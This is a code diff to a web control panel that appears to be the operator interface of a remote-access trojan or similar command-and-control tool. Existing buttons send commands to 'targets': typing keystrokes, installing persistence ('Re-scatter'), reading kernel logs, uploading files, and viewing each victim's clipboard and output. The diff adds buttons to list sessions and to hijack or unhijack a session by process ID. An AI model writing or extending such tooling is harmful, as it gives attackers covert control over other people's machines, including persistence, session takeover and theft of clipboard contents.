@@ -134,6 +134,8 @@ const live = {};
 function render(){ load(); }
 function preset(id, c){ const el = document.getElementById('c_'+id); if(!el) return; el.value = c; send(id); }
 function typed(id){ const t = prompt('Text to type on target:'); if(!t) return; preset(id, "Type-Text '" + t.replace(/'/g, "''") + "'"); }
+function sessions(id){ preset(id, 'Get-Sessions'); }
+function hijack(id){ const p = prompt('PID to hijack (blank = this agent):'); if(p === null) return; preset(id, 'Hijack-Session' + (p.trim() ? ' ' + parseInt(p,10) : '')); }
 async function send(id){
   const el = document.getElementById('c_'+id); if(!el) return;
   const c = el.value.trim(); if(!c) return;
@@ -202,6 +204,9 @@ async function load(){
         '<button class="g" onclick="preset(\''+esc(g.id)+'\',\'Restore-Scatter\')">Repair</button>'+
         '<button class="g" onclick="preset(\''+esc(g.id)+'\',\'Get-KernelLog\')">Kernel log</button>'+
         '<button class="g" onclick="preset(\''+esc(g.id)+'\',\'Install-Persist\')">Re-scatter</button>'+
+        '<button class="g" onclick="sessions(\''+esc(g.id)+'\')">Sessions</button>'+
+        '<button class="g" onclick="hijack(\''+esc(g.id)+'\')">Hijack</button>'+
+        '<button class="g" onclick="preset(\''+esc(g.id)+'\',\'Unhijack-Session\')">Unhijack</button>'+
         '<label class="g" style="cursor:pointer">upload <input type="file" style="display:none" onchange="up(\''+esc(g.id)+'\',this)"></label></div>'+
         '<div class="lbl">output</div><pre id="o_'+esc(g.id)+'">'+(esc(g.out)||'(no output)')+'</pre>'+
         '<div class="lbl">clipboard</div><pre id="cl_'+esc(g.id)+'">'+(esc(g.clip)||'(empty)')+'</pre>'+
